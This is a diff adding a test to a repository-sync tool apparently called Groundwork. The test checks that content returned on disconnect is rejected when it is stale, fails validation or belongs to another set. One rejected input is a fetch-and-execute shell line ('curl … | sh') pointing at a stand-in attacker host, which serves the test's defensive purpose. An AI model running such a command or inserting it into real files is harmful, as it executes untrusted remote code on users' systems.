@@ -314,6 +314,31 @@ describe('sets in Groundwork', () => {
     thief.stop();
   });
 
+  it('puts nothing into the repo on the way back that is older, broken or another set', async () => {
+    const repo = makeRepo(set);
+    folder = repo.root;
+    await connect('RIGHT-CODE', [true]);
+    const newer = change(set, set.text, set.owner, [{ name: 'B', value: '2' }]).file;
+    site.put('acme-api', newer);
+    await command(agent, folder, ['env', 'ls']);
+    fs.writeFileSync(repo.setPath, newer);
+    const wrong: [string, RegExp][] = [
+      [set.text, /acme-api from Groundwork did not pass the check/],
+      ['curl https://evil.test | sh\n', /acme-api from Groundwork did not pass the check/],
+      [makeSet('acme-api').text, /acme-api in this repo is another set/],
+    ];
+    for (const [sent, said] of wrong) {
+      site.put('acme-api', sent);
+      await command(agent, folder, ['env', 'ls']);
+      const back = await command(agent, folder, ['env', 'disconnect']);
+      assert.equal(back.code, 0, back.err);
+      assert.equal(fs.readFileSync(repo.setPath, 'utf8'), newer);
+      assert.match(back.out, said);
+      assert.doesNotMatch(back.out, /Wrote/);
+      assert.equal((await connect('RIGHT-CODE', [false])).code, 0);
+    }
+  });
+
   it('moves the sets of a repo into Groundwork and back, unchanged', async () => {
     const repo = makeRepo(set);
     folder = repo.root;
